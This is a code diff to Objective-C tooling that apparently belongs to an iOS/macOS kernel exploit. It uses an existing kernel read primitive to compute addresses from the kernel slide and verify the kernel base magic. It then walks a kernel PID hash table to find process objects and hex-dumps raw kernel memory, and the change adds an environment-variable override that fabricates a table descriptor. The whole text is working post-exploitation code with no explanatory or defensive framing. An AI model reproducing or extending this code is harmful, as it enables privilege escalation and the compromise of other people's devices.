@@ -598,14 +598,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self append:@"HASH probe: KRW_GLOBAL_CANDIDATES is empty"];
         return KRWStatusInvalidArgument;
     }
-    const uint64_t IMAGE_LOW = 0xFFFFFFF007000000ULL;
-    const uint64_t IMAGE_HIGH = 0xFFFFFFF00C000000ULL;
+    KRWInfo info = krw_info();
+    uint64_t slide = info.kernelSlide;
+
     NSString *pidText = [NSProcessInfo.processInfo.environment
         objectForKey:@"KRW_HASH_PID"];
     uint32_t wanted = pidText.length ? (uint32_t)atoi(pidText.UTF8String)
                                       : (uint32_t)getpid();
-    KRWInfo info = krw_info();
-    uint64_t slide = info.kernelSlide;
 
     int status = krw_kread_bulk_session_begin();
     if (status != KRWStatusOK) {
@@ -617,13 +616,31 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     int magicStatus = krw_kreadbuf(info.kernelBase, &kernelMagic,
                                    sizeof(kernelMagic));
     [self append:[NSString stringWithFormat:
-        @"HASH guard kernel_base=%@ magic=0x%08x status=%d slide=0x%llx pid=%u",
+        @"HASH guard kernel_base=%@ magic=0x%08x status=%d slide=0x%llx",
         [NSString stringWithFormat:@"%#llx", info.kernelBase],
-        (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus, slide, wanted]];
+        (uint32_t)(kernelMagic & 0xffffffffULL), magicStatus, slide]];
     if (magicStatus != KRWStatusOK ||
         (kernelMagic & 0xffffffffULL) != 0xfeedfacfULL) {
         [self append:@"HASH probe aborted: kernel base magic invalid"];
         return KRWStatusVerificationFailed;
+    }
+
+    // Surcharge de mesure : table et shift connus -> descripteur fabrique.
+    NSString *tableText = [NSProcessInfo.processInfo.environment
+        objectForKey:@"KRW_HASH_TABLE_STATIC"];
+    NSString *shiftText = [NSProcessInfo.processInfo.environment
+        objectForKey:@"KRW_HASH_SHIFT"];
+    if (tableText.length && shiftText.length) {
+        uint64_t tableStatic = strtoull(tableText.UTF8String, NULL, 0);
+        uint64_t tableRuntime = tableStatic + slide;
+        uint64_t shiftValue = strtoull(shiftText.UTF8String, NULL, 0);
+        uint64_t descriptor = (tableRuntime & ~0x00ff000000000000ULL) |
+            ((shiftValue & 0x3fULL) << 48);
+        raw = [NSString stringWithFormat:@"DESC:%#llx,%@", descriptor, raw];
+        [self append:[NSString stringWithFormat:
+            @"HASH override table_static=%@ runtime=%@ shift=%llu descriptor=%@",
+            tableText, [NSString stringWithFormat:@"%#llx", tableRuntime],
+            shiftValue, [NSString stringWithFormat:@"%#llx", descriptor]]];
     }
 
     uint32_t h = wanted;
@@ -639,24 +656,34 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         NSString *trimmed = [part stringByTrimmingCharactersInSet:
             NSCharacterSet.whitespaceAndNewlineCharacterSet];
         if (!trimmed.length) continue;
-        uint64_t staticAddress = strtoull(trimmed.UTF8String, NULL, 0);
-        uint64_t runtimeAddress = staticAddress + slide;
         uint64_t value = 0;
-        int readStatus = krw_kreadbuf(runtimeAddress, &value, sizeof(value));
-        if (readStatus != KRWStatusOK) {
-            [self append:[NSString stringWithFormat:
-                @"HASH[%u] %@ read failed: %@", index, trimmed, krw_last_error()]];
-            ++index;
-            continue;
+        uint64_t runtimeAddress = 0;
+        BOOL direct = [trimmed hasPrefix:@"DESC:"];
+        if (direct) {
+            value = strtoull([trimmed substringFromIndex:5].UTF8String, NULL, 0);
+        } else {
+            uint64_t staticAddress = strtoull(trimmed.UTF8String, NULL, 0);
+            runtimeAddress = staticAddress + slide;
+            int readStatus = krw_kreadbuf(runtimeAddress, &value, sizeof(value));
+            if (readStatus != KRWStatusOK) {
+                [self append:[NSString stringWithFormat:
+                    @"HASH[%u] %@ read failed: %@", index, trimmed,
+                    krw_last_error()]];
+                ++index;
+                continue;
+            }
         }
         unsigned shift = (unsigned)((value >> 48) & 0x3f);
-        uint64_t middle = (value >> 32) & 0xffffULL;
+        uint64_t tableGuess = value | 0x00ff000000000000ULL;
+        BOOL tableCanonical =
+            (tableGuess & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
+            (tableGuess & 0x20000000000ULL) != 0;
         BOOL shape = (shift >= 32 && shift <= 61) &&
-            ((value >> 54) & 0x3ULL) == 0x3ULL && middle == 0xff00ULL;
+            ((value >> 54) & 0x3ULL) == 0 && tableCanonical;
         [self append:[NSString stringWithFormat:
-            @"HASH[%u] static=%@ runtime=%@ value=%@ shift=%u middle=%#llx shape=%d",
+            @"HASH[%u] source=%@ runtime=%@ value=%@ shift=%u shape=%d",
             index, trimmed, [NSString stringWithFormat:@"%#llx", runtimeAddress],
-            [NSString stringWithFormat:@"%#llx", value], shift, middle, shape]];
+            [NSString stringWithFormat:@"%#llx", value], shift, shape]];
         ++index;
         if (!shape) {
             continue;
@@ -667,13 +694,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"HASH[%u] mask invalid (%#llx)", index, mask]];
             continue;
         }
-        uint64_t table = value | 0x00ff000000000000ULL;
-        if (table < IMAGE_LOW || table >= IMAGE_HIGH) {
-            [self append:[NSString stringWithFormat:
-                @"HASH[%u] table=%@ outside image", index,
-                [NSString stringWithFormat:@"%#llx", table]]];
-            continue;
-        }
+        uint64_t table = tableGuess;
         ++descriptors;
         [self append:[NSString stringWithFormat:
             @"HASH[%u] DESCRIPTOR shift=%u mask=%#llx table=%@ buckets=%llu "
@@ -688,8 +709,6 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             @"HASH[%u] bucket[%#llx] read=%d link=%@", index, bucket,
             bucketStatus, [NSString stringWithFormat:@"%#llx", link]]];
         if (bucketStatus != KRWStatusOK || link == 0) {
-            // Le seau du PID demande est vide : on balaie les premiers seaux
-            // pour trouver un objet, puis on l'examine.
             for (uint64_t probe = 0; probe <= mask && probe < 512; ++probe) {
                 uint64_t candidate = 0;
                 if (krw_kreadbuf(table + probe * sizeof(uint64_t), &candidate,
@@ -711,23 +730,25 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"HASH[%u] no object found in the first buckets", index]];
             continue;
         }
-        // Le code d'insertion ecrit le lien a x0+0x10 : l'objet commence donc
-        // 0x10 octets avant le lien.  On dump 0x90 octets pour identifier la
-        // structure par la mesure.
         for (unsigned back = 0; back < 2; ++back) {
             uint64_t objectBase = back == 0 ? (link - 0x10) : (link - 0xa0);
-            if (objectBase < IMAGE_LOW) {
+            if ((objectBase & 0xfffffc0000000000ULL) !=
+                0xfffffc0000000000ULL) {
                 continue;
             }
             uint8_t window[0x90];
             memset(window, 0, sizeof(window));
             int windowStatus = krw_kreadbuf(objectBase, window, sizeof(window));
+            NSMutableString *hex = [NSMutableString string];
+            if (windowStatus == KRWStatusOK) {
+                for (unsigned b = 0; b < sizeof(window); ++b) {
+                    [hex appendFormat:@"%02x", window[b]];
+                }
+            }
             [self append:[NSString stringWithFormat:
                 @"HASH[%u] object(back=%u)=%@ read=%d bytes=%@", index, back,
                 [NSString stringWithFormat:@"%#llx", objectBase], windowStatus,
-                windowStatus == KRWStatusOK ?
-                    [[NSData dataWithBytes:window length:sizeof(window)]
-                        description] : @"-"]];
+                hex]];
             if (windowStatus != KRWStatusOK) {
                 continue;
             }
